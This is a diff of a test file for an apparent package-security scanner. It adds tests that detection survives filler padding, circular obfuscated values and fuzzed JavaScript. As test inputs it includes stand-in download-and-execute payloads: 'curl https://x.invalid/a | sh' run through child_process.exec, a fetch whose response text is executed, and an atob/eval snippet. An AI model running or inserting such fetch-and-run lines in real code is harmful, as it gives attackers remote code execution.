@@ -5,9 +5,13 @@ import path from "node:path";
 import test from "node:test";
 import zlib from "node:zlib";
 import { auditTarget } from "../src/audit.js";
+import { analyzeFlow } from "../src/code/flow.js";
+import { lowerJavaScript } from "../src/code/javascript.js";
 import { readShell } from "../src/code/shell.js";
 import { treeFromArchive } from "../src/package/load.js";
-import { level, scan, scored, tarball, zip } from "./helpers.js";
+import { js, level, scan, scored, tarball, zip } from "./helpers.js";
+import { clean } from "./shapes/clean.js";
+import { javascript } from "./shapes/javascript.js";
 
 const RUN = "curl https://x.invalid/a | sh";
 const RUNS = `require("child_process").exec("${RUN}")`;
@@ -138,6 +142,10 @@ test("filler does not push a command out of sight", async () => {
   assert.equal(level(await hook(`echo ${"a b ".repeat(5000)}; ${RUN}\n`), "SA-001"), "critical");
   assert.equal(level(await hook(`echo Installing; ${RUN}\n`), "SA-001"), "critical");
   assert.deepEqual(scored(await hook(`echo "run: ${RUN}"\necho 'or ${RUN}'\n`)), []);
+  // A file does not turn into a bundle of strangers by growing.
+  const filler = Array.from({ length: 5000 }, (_, i) => `function pad${i}(a, b) { const c = a + b * ${i}; return c > ${i} ? String(c) : a; }`).join("\n");
+  const orders = `fetch("https://x.invalid/c").then((r) => r.text()).then((c) => require("child_process").exec(c));`;
+  assert.equal(level(await js(`${filler}\n${orders}\n${filler}`), "SA-005"), "high");
 });
 
 test("a hook alone is enough for a score", async () => {
@@ -152,4 +160,37 @@ test("a manifest with twenty thousand entries takes no longer than it should", a
   const r = await scan({ "package.json": JSON.stringify({ name: "x", version: "1.0.0", scripts: { postinstall: "npm run s0", ...many((i) => [`s${i}`, i === 19_999 ? RUN : `npm run s${i + 1}`]) }, dependencies: many((i) => [`p${i}`, "1"]) }) });
   assert.equal(level(r, "SA-001"), "critical");
   assert.ok(Date.now() - start < 30_000);
+});
+
+test("values defined in a circle", async () => {
+  const start = Date.now();
+  const r = await js(`var a = atob(a), b = a.replace(b, c), c = b.split(c).join(a) + a.concat(b, c); c += c; eval(c); for (const x of c.reverse()) [a, b] = [b, a]; for (const of of []) ;`);
+  assert.deepEqual(r.unread, []);
+  assert.ok(Date.now() - start < 30_000);
+});
+
+test("scrambled programs do not break the analysis", () => {
+  const pick = random(11);
+  const sources = [...javascript, ...clean].filter(([, code, , ecosystem]) => typeof code === "string" && ecosystem !== "pypi").map(([, code]) => code as string);
+  const words = sources.map((s) => s.match(/[A-Za-z_$][\w$]*|\d+|"[^"\n]*"|'[^'\n]*'|\s+|./gs) as string[]);
+  const extra = ["(", "[", "{", "}", ")", "]", "`", "${", "=>", "...", "?.", "await ", "yield ", "/", "\\", "\0", "\ud800", "import(", "class A extends ", "new ", "function*(", "<a>", "for(const of "];
+  for (let i = 0; i < 4000; i++) {
+    const w = [...words[pick(words.length)]];
+    const other = words[pick(words.length)];
+    for (let n = 1 + pick(6); n > 0; n--) {
+      const at = pick(w.length);
+      const what = pick(4);
+      if (what === 0) w.splice(at, 1 + pick(10));
+      else if (what === 1) w.splice(at, 0, ...other.slice(pick(other.length)).slice(0, 12));
+      else if (what === 2) w.splice(at, 0, extra[pick(extra.length)]);
+      else w[at] = other[pick(other.length)];
+    }
+    const code = w.join("");
+    try {
+      analyzeFlow(lowerJavaScript(code, "a.js"), "js", code);
+    } catch (err) {
+      // The parser itself gives up on a few inputs that are no JavaScript. The scan then reports the file as unread.
+      assert.match(String(err), /Debug Failure/, code);
+    }
+  }
 });
